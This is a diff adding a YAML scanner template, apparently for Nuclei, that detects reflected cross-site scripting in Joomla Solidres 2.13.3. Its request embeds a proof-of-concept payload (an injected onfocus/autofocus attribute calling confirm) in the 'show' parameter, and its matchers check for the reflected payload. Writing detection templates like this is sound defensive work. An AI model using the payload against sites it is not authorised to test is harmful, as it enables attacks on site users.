@@ -1,0 +1,32 @@
+id: joomla-solidres-xss
+info:
+  name: Joomla Solidres 2.13.3 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - joomla
+  - unauth
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/joomla/greenery_hub/index.php/en/hotels/reservations?location=d2tff&task=hub.search&ordering=score&direction=desc&type_id=0&show=db8ck%22onfocus=%22confirm(document.domain)%22autofocus=%22xwu0k'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - onfocus="confirm(document.domain)"autofocus
+    - com_solidres
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - joomla
